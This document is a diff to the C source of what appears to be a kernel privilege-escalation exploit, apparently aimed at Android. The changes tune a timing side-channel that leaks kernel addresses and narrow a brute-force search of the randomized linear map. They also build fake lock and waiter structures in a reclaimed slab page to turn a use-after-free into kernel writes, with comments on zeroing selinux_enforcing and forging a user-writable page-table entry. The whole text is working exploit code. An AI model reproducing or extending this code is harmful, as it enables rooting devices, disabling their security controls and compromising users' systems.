@@ -7,13 +7,16 @@
 #define KS_PAGE 4096u
 #define KS_HASH 1024u
 #define KS_PILE 2048u
-#define KS_TEST_PAGES 16384u
+#define KS_TEST_PAGES 32768u
 #define KS_REPEATS 20u
 #define RECLAIM_DATA MM_SLAB_SIZE
 #define RECLAIM_LOCK_OFF 0x100u
 #define RECLAIM_WAITER_OFF 0x140u
 #define RECLAIM_FOPS_OFF 0x200u
 #define RECLAIM_TASK_OFF 0x400u
+#define RECLAIM_WRITE_SLOT_BASE 0x2000u
+#define RECLAIM_WRITE_SLOT_STRIDE 0x80u
+#define RECLAIM_WRITE_SLOT_COUNT 4u
 #define MM_PARTIALS 8u
 #define RECLAIM_PAGES 1024u
 #define KS_HITS 16u
@@ -41,6 +44,11 @@ static int (*g_reclaim_svs)[2];
 static uint8_t *g_reclaim_payload;
 static unsigned g_reclaim_made;
 static int g_reclaim_lifo;
+static int g_ks_keepalive;
+static gl_word g_last_leaked_mm;
+static gl_word g_last_page_base;
+static gl_word g_mm_search_low = KS_MM_LOW;
+static gl_word g_mm_search_span;
 
 static unsigned g_mm_obj_size = MM_OBJ_SIZE;
 
@@ -54,6 +62,7 @@ struct ks_shared {
     uintptr_t hits[KS_HITS];
     uint64_t hit_ns[KS_HITS];
     uint64_t probe_median_ns, probe_min_ns;
+    volatile unsigned done;
 };
 
 static uint8_t ks_pile_page[KS_PAGE] __attribute__((aligned(KS_PAGE)));
@@ -149,6 +158,13 @@ static void ks_find_collisions_child(void) {
     for (unsigned i = 0; i < KS_HITS; i++) {
         ks_state->hits[i] = top[i].addr;
         ks_state->hit_ns[i] = top[i].ns;
+    }
+    if (g_ks_keepalive) {
+        ks_futex((uint32_t *)&ks_pile_page[128], FUTEX_WAKE_PRIVATE, KS_PILE);
+        for (unsigned i = 0; i < made; i++)
+            pthread_join(tids[i], 0);
+        __atomic_store_n(&ks_state->done, 1, __ATOMIC_RELEASE);
+        return;
     }
     _exit(0);
 }
@@ -257,6 +273,8 @@ static int ks_on_mm_grid(gl_word mm) {
 
 static uint64_t ks_mm_total_span(void) {
 #if GL_WORD == 8
+    if (g_dmap_mode)
+        return 0x3f00000000ull; /* cover the randomized 256GB linear map */
     uint64_t total = 0;
     int fd = open("/proc/meminfo", O_RDONLY | O_CLOEXEC);
     if (fd >= 0) {
@@ -349,12 +367,13 @@ static gl_word ks_run_brute_step(unsigned model, uint32_t hashsize, unsigned hit
     pthread_t tids[KS_BRUTE_THREADS];
     struct ks_brute args[KS_BRUTE_THREADS];
     unsigned running = 0;
-    gl_word per = (gl_word)(ks_mm_total_span() / KS_BRUTE_THREADS);
+    gl_word span = g_mm_search_span ? g_mm_search_span : (gl_word)ks_mm_total_span();
+    gl_word per = span / KS_BRUTE_THREADS;
     *candidates = 0;
     *samples = 0;
     for (unsigned i = 0; i < KS_BRUTE_THREADS; i++) {
         memset(&args[i], 0, sizeof(args[i]));
-        args[i].start = (gl_word)KS_MM_LOW + i * per;
+        args[i].start = g_mm_search_low + i * per;
         args[i].end = args[i].start + per;
         args[i].hashsize = hashsize;
         args[i].model = model;
@@ -383,15 +402,6 @@ static gl_word ks_run_brute(unsigned model, uint32_t hashsize, unsigned hits, un
                             unsigned *samples) {
     return ks_run_brute_step(model, hashsize, hits, tolerate, grid_only, GL_WORD, candidates,
                              sample, samples);
-}
-
-static unsigned ks_hits_matching(gl_word mm, unsigned model, uint32_t hashsize) {
-    uint32_t h = ks_hash(ks_state->target, mm, model, hashsize);
-    unsigned n = 0;
-    for (unsigned i = 0; i < KS_HITS; i++)
-        if (ks_hash(ks_state->hits[i], mm, model, hashsize) == h)
-            n++;
-    return n;
 }
 
 struct ks_size_rank {
@@ -433,20 +443,10 @@ static void ks_report_probe(void) {
     info("probe median %llu ns, floor %llu ns, %u slow of %u", (unsigned long long)
          ks_state->probe_median_ns, (unsigned long long)ks_state->probe_min_ns, ks_state->slow,
          KS_TEST_PAGES - 1u);
-    for (unsigned i = 0; i < KS_REPORT_HITS && i < KS_HITS; i++)
+    info("target at %llx", (unsigned long long)ks_state->target);
+    for (unsigned i = 0; i < KS_HITS; i++)
         info("hit %u at %llx took %llu ns", i, (unsigned long long)ks_state->hits[i],
              (unsigned long long)ks_state->hit_ns[i]);
-}
-
-static void ks_report_candidate(gl_word mm) {
-    for (unsigned shift = MM_SLAB_SHIFT; shift <= MM_SLAB_SHIFT + KS_SLAB_SHIFTS; shift++) {
-        uint32_t within = (uint32_t)(mm & ((1u << shift) - 1u));
-        if (within % g_mm_obj_size == 0)
-            info("candidate %llx is slot %u of a %u byte slab", GL_A(mm),
-                 within / g_mm_obj_size, 1u << shift);
-    }
-    info("candidate %llx sits %u into a %u byte slab", GL_A(mm),
-         (uint32_t)(mm & (MM_SLAB_SIZE - 1u)), MM_SLAB_SIZE);
 }
 
 static gl_word ks_solve_mm(void) {
@@ -455,6 +455,11 @@ static gl_word ks_solve_mm(void) {
     uint32_t candidates;
     unsigned samples;
     unsigned sizes = ks_rank_hashsizes(order);
+    if (ks_state->slow < KS_SOLVE_HITS) {
+        ks_report_probe();
+        bad("too few slow probes (%u < %u), retry needed", ks_state->slow, KS_SOLVE_HITS);
+        return 0;
+    }
     for (unsigned tolerate = 0; tolerate <= KS_TOLERATE; tolerate++) {
         for (unsigned i = 0; i < sizes; i++) {
             unsigned hits = ks_required_hits(order[i].hashsize) + tolerate;
@@ -474,60 +479,14 @@ static gl_word ks_solve_mm(void) {
             }
         }
     }
-    for (unsigned i = 0; i < sizes && i < KS_WIDE_SIZES; i++) {
-        unsigned hits = ks_required_hits(order[i].hashsize) + KS_EVIDENCE;
-        if (hits > KS_HITS)
-            hits = KS_HITS;
-        for (unsigned model = 0; model < KS_KEY_MODELS; model++) {
-            ks_run_brute_step(model, order[i].hashsize, hits, 0, 0, KS_WIDE_STEP, &candidates,
-                              sample, &samples);
-            if (candidates != 1)
-                continue;
-            g_ks_key_model = model;
-            g_ks_hashsize = order[i].hashsize;
-            info("solved %llx off grid, %u of %u probes agree", GL_A(sample[0]),
-                 ks_hits_matching(sample[0], model, order[i].hashsize), KS_HITS);
-            ks_report_candidate(sample[0]);
-            return sample[0];
-        }
-    }
-#if GL_WORD == 8
-    for (unsigned i = 0; i < sizes && i < KS_WIDE_SIZES; i++) {
-        unsigned need = ks_required_hits(order[i].hashsize);
-        if (need < KS_SOLVE_HITS)
-            need = KS_SOLVE_HITS;
-        for (unsigned tolerate = 0; tolerate <= KS_TOLERATE; tolerate++) {
-            unsigned hits = need + tolerate;
-            if (hits > KS_HITS)
-                break;
-            ks_run_brute_step(0, order[i].hashsize, hits, tolerate, 0, KS_WIDE_STEP, &candidates,
-                              sample, &samples);
-            if (candidates != 1)
-                continue;
-            g_ks_key_model = 0;
-            g_ks_hashsize = order[i].hashsize;
-            info("solved %llx grid free at hashsize %u, %u of %u probes agree", GL_A(sample[0]),
-                 order[i].hashsize, ks_hits_matching(sample[0], 0, order[i].hashsize), KS_HITS);
-            ks_report_candidate(sample[0]);
-            return sample[0];
-        }
-    }
-#endif
+    /* No expensive wide-space fallback here: a miss should fail fast so the
+     * caller can retry instead of hanging the one-shot for minutes. */
     ks_report_probe();
     info("window %llx to %llx", GL_A((gl_word)KS_MM_LOW),
          GL_A((gl_word)(KS_MM_LOW + ks_mm_total_span())));
     for (unsigned i = 0; i < sizes; i++)
         info("tried hashsize %u, %u hits, rank %u", order[i].hashsize,
              ks_required_hits(order[i].hashsize), order[i].ratio);
-    for (unsigned model = 0; model < KS_KEY_MODELS; model++) {
-        ks_run_brute(model, KS_HASH, KS_SOLVE_HITS, 0, 0, &candidates, sample, &samples);
-        bad("off grid with the %s, %u candidates", ks_key_model_name(model), candidates);
-        for (unsigned j = 0; j < samples; j++) {
-            info("candidate %llx has %u of %u probes agreeing", GL_A(sample[j]),
-                 ks_hits_matching(sample[j], model, KS_HASH), KS_HITS);
-            ks_report_candidate(sample[j]);
-        }
-    }
     return 0;
 }
 
@@ -574,15 +533,31 @@ static void make_reclaimed_leak_payload(gl_word value, gl_word target) {
     slab_u32(payload, RTW_PRIO, 0x7fffffffu);
 }
 
+static void make_pgd_write_payload(gl_word value, gl_word target) {
+    memset(payload, 0, sizeof(payload));
+    slab_word(payload, RTW_PARENT_COLOR, value);
+    slab_word(payload, RTW_RB_RIGHT, 0);
+    slab_word(payload, RTW_RB_LEFT, target);
+    slab_word(payload, RTW_TASK, PI_TASK);
+    slab_word(payload, RTW_LOCK, g_fake_lock);
+    slab_u32(payload, RTW_PRIO, 0x7fffffffu);
+}
+
 static void fill_reclaim_payload(uint8_t *p, gl_word page_base) {
     memset(p, 0, MM_SLAB_SIZE);
+    if (g_dmap_mode) {
+        /* L1 (PGD) entry 2: 1GB block mapping phys 0x80000000 at VA 0x80000000.
+         * normal WB attr index 4, SH inner, AF=1, nG=1, AP=EL0 RW. */
+        slab_word(p, 0x10, 0x80000F51ull);
+    }
     gl_word lock = page_base + RECLAIM_LOCK_OFF;
     gl_word waiter = page_base + RECLAIM_WAITER_OFF;
     gl_word task = page_base + RECLAIM_TASK_OFF;
 
     slab_word(p, RECLAIM_LOCK_OFF + RTM_WAITERS, waiter);
     slab_word(p, RECLAIM_LOCK_OFF + RTM_LEFTMOST, waiter);
-    slab_word(p, RECLAIM_LOCK_OFF + RTM_OWNER, task | 1u);
+    if (!g_profile.exploit.lock_no_owner)
+        slab_word(p, RECLAIM_LOCK_OFF + RTM_OWNER, task | 1u);
 
     slab_word(p, RECLAIM_WAITER_OFF + RTW_PARENT_COLOR, 1);
     slab_word(p, RECLAIM_WAITER_OFF + RTW_TASK, PI_TASK);
@@ -606,6 +581,21 @@ static void fill_reclaim_payload(uint8_t *p, gl_word page_base) {
     slab_word(p, RECLAIM_FOPS_OFF + FOPS_MMAP, fops_fn(ASHMEM_MMAP));
     slab_word(p, RECLAIM_FOPS_OFF + FOPS_OPEN, fops_fn(ASHMEM_OPEN));
     slab_word(p, RECLAIM_FOPS_OFF + FOPS_RELEASE, fops_fn(ASHMEM_RELEASE));
+
+    /* Independent fake lock/waiter pairs for pre-root UAF writes (e.g. zeroing
+     * selinux_enforcing one byte at a time when /dev/ashmem is SELinux-denied). */
+    for (unsigned i = 0; i < RECLAIM_WRITE_SLOT_COUNT; i++) {
+        unsigned loff = RECLAIM_WRITE_SLOT_BASE + i * RECLAIM_WRITE_SLOT_STRIDE;
+        unsigned woff = loff + 0x40u;
+        gl_word wl = page_base + loff;
+        gl_word ww = page_base + woff;
+        slab_word(p, loff + RTM_WAITERS, ww);
+        slab_word(p, loff + RTM_LEFTMOST, ww);
+        slab_word(p, woff + RTW_PARENT_COLOR, 1);
+        slab_word(p, woff + RTW_TASK, PI_TASK);
+        slab_word(p, woff + RTW_LOCK, wl);
+        slab_u32(p, woff + RTW_PRIO, 0);
+    }
 }
 
 static int setup_socket_reclaim(gl_word page_base) {
@@ -641,9 +631,6 @@ static int launch_socket_reclaim(void) {
 }
 
 static gl_word ks_forced_mm(void) {
-    const char *e = getenv("GHOSTLOCK_MM");
-    if (e && *e)
-        return (gl_word)strtoull(e, 0, 0);
     return (gl_word)MM_HARDCODE;
 }
 
@@ -711,6 +698,20 @@ static int prepare_reclaimed_page(void) {
              ks_key_model_name(g_ks_key_model), g_ks_hashsize);
     }
     gl_word page_base = leaked_mm & ~(gl_word)(MM_SLAB_SIZE - 1);
+    g_last_leaked_mm = leaked_mm;
+    g_last_page_base = page_base;
+    if (g_dmap_mode) {
+        uint64_t off = (uint64_t)leaked_mm - (uint64_t)KS_MM_LOW;
+        uint64_t q = off >> 30;
+        uint64_t kmin = q > 3 ? q - 3 : 0;
+        g_mm_search_low = KS_MM_LOW + (kmin << 30);
+        uint64_t span = (q - kmin + 4) << 30;
+        if (span > 0x3f00000000ull)
+            span = 0x3f00000000ull;
+        g_mm_search_span = (gl_word)span;
+        info("linear-map search narrowed to 0x%llx + 0x%llx",
+             GL_A(g_mm_search_low), GL_A(g_mm_search_span));
+    }
     if (!ks_on_mm_grid(leaked_mm)) {
         bad("mm sits %u into its %u byte slab, not a multiple of 0x%x, so the page base is unsafe",
             (uint32_t)(leaked_mm - page_base), MM_SLAB_SIZE, g_mm_obj_size);
